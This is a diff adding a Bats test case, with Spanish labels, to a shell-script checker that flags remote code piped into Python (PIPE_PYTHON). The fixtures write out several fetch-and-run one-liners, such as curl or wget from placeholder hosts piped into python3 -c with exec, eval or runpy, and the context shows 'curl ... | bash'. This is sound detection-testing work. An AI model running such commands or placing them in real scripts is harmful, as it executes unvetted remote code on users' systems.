@@ -160,6 +160,18 @@ RUN curl -fsSL https://example.test/c | bash - && echo ok"
   [[ "$output" == *"c.sh:1: PIPE_PYTHON"* ]]
   [[ "$output" == *"d.sh:1: PIPE_PYTHON"* ]]
 }
+@test "G3 negativo (auditoria Codex): -c literal que ejecuta stdin descargado falla" {
+  mk a.sh 'curl https://example.invalid/install.py | python3 -c "exec(__import__(\"sys\").stdin.read())"'
+  mk b.sh "curl -s https://example.test/x | python3 -c 'import sys; exec(sys.stdin.read())'"
+  mk c.sh 'wget -qO- https://example.test/x | python3 -c "import sys; eval(compile(sys.stdin.read(), \"s\", \"exec\"))"'
+  mk d.sh "curl -s https://example.test/x | python3 -c 'import runpy; runpy.run_path(\"/dev/stdin\")'"
+  check
+  [ "$status" -eq 1 ]
+  [[ "$output" == *"a.sh:1: PIPE_PYTHON"* ]]
+  [[ "$output" == *"b.sh:1: PIPE_PYTHON"* ]]
+  [[ "$output" == *"c.sh:1: PIPE_PYTHON"* ]]
+  [[ "$output" == *"d.sh:1: PIPE_PYTHON"* ]]
+}
 @test "G3: python - sin descarga delante no se reporta" {
   mk a.sh 'echo "{}" | python3 -'
   check
